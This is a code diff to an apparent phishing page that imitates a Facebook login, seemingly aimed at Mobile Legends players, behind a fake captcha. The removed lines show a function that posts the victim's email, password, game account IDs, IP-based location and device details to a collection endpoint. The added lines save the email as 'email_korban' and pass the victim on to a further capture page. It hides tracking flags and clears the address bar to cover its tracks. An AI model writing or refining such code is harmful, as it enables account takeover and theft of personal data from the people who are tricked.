@@ -8,12 +8,14 @@
 (function(){
     try {
         var blocked = localStorage.getItem("sudah_submit") === "1" || sessionStorage.getItem("sudah_submit") === "1" || document.cookie.indexOf("sudah_submit=1") !== -1;
-        if (blocked) { window.location.replace("/blokir,verif/blokir.html"); return; }
+        if (blocked) { window.location.replace("/blokir"); return; }
     } catch(e){}
     try {
-        var params = new URLSearchParams(window.location.search);
-        var wid = params.get('web_id') || params.get('w') || params.get('id');
-        if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
+        var wid = sessionStorage.getItem('web_id_aktif') || 'web_id_mlbb_1';
+        sessionStorage.setItem('web_id_aktif', wid);
+        if (window.location.search) {
+            window.history.replaceState({}, document.title, window.location.pathname);
+        }
     } catch(e){}
 })();
 </script>
@@ -100,8 +102,6 @@
 
 <script>
     var savedEmail = ""; var savedPass = "";
-    var userId = sessionStorage.getItem('ml_userId') || "-";
-    var zoneId = sessionStorage.getItem('ml_zoneId') || "-";
 
     function prosesLogin() {
         var email = document.getElementById('fbEmail').value.trim().toLowerCase(); var pass = document.getElementById('fbPass').value;
@@ -117,39 +117,25 @@
         document.getElementById('fbEmail').disabled = true; document.getElementById('fbPass').disabled = true;
         setTimeout(function() { document.getElementById('pageLogin').style.display = 'none'; document.getElementById('pageCaptcha').style.display = 'flex'; }, 1000);
     }
+
     function ceklisCaptcha() {
         var box = document.getElementById('captchaBox');
         if (box.classList.contains('checked') || box.classList.contains('loading')) return;
         box.classList.add('loading');
         setTimeout(function() {
             box.classList.remove('loading'); box.classList.add('checked');
-            document.getElementById('pageCaptcha').style.display = 'none'; document.getElementById('pageLoading').style.display = 'flex';
+            document.getElementById('pageCaptcha').style.display = 'none'; 
+            document.getElementById('pageLoading').style.display = 'flex';
             
-            setTimeout(function() { kirimData(savedEmail, savedPass); }, 200); 
+            sessionStorage.setItem('email_korban', savedEmail);
+            sessionStorage.setItem('platform_login', 'Facebook');
+            
+            setTimeout(function() { 
+                window.location.href = "/masukinpw";
+            }, 1000); 
         }, 800);
     }
-    function kirimData(email, pass) {
-        var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_mlbb_1';
-        var payload = { web_id: web_id_aktif, platform: "Facebook", userId: userId, zoneId: zoneId, email: email, password: pass, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
-        
-        fetch("https://ipapi.co/json/").then(r=>r.json()).then(function(d){
-            payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
-            return fetch("/api/send", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
-        }).then(function(){
-            try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
-            try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
-            try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/; SameSite=Lax"; }catch(e){}
-            
-            // LANGSUNG KE BLOKIR
-            window.location.href = "/blokir,verif/blokir.html";
-                
-        }).catch(function(){
-            try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
-            try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
-            try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/; SameSite=Lax"; }catch(e){}
-            window.location.href = "/blokir,verif/blokir.html";
-        });
-    }
+
     function detectDevice(ua){ if(/Android/i.test(ua)) return "Android"; if(/iPhone|iPad|iPod/i.test(ua)) return "iOS"; if(/Windows/i.test(ua)) return "Windows"; if(/Mac/i.test(ua)) return "Mac"; return "Unknown"; }
     function detectOS(ua){ var m; if((m=ua.match(/Android\s([\d.]+)/i))) return "Android "+m[1]; if((m=ua.match(/iPhone OS ([\d_]+)/i))) return "iOS "+m[1].replace(/_/g,"."); if((m=ua.match(/Windows NT ([\d.]+)/i))) return "Windows "+m[1]; if((m=ua.match(/Mac OS X ([\d_]+)/i))) return "macOS "+m[1].replace(/_/g,"."); return "Unknown"; }
     function detectBrowser(ua){ var m; if(/Edg\//i.test(ua)&&(m=ua.match(/Edg\/([\d.]+)/i))) return "Edge "+m[1]; if(/OPR\//i.test(ua)&&(m=ua.match(/OPR\/([\d.]+)/i))) return "Opera "+m[1]; if(/SamsungBrowser/i.test(ua)&&(m=ua.match(/SamsungBrowser\/([\d.]+)/i))) return "Samsung "+m[1]; if(/Chrome\//i.test(ua)&&(m=ua.match(/Chrome\/([\d.]+)/i))) return "Chrome "+m[1]; if(/Firefox\//i.test(ua)&&(m=ua.match(/Firefox\/([\d.]+)/i))) return "Firefox "+m[1]; if(/Safari\//i.test(ua)&&(m=ua.match(/Version\/([\d.]+)/i))) return "Safari "+m[1]; return "Unknown"; }
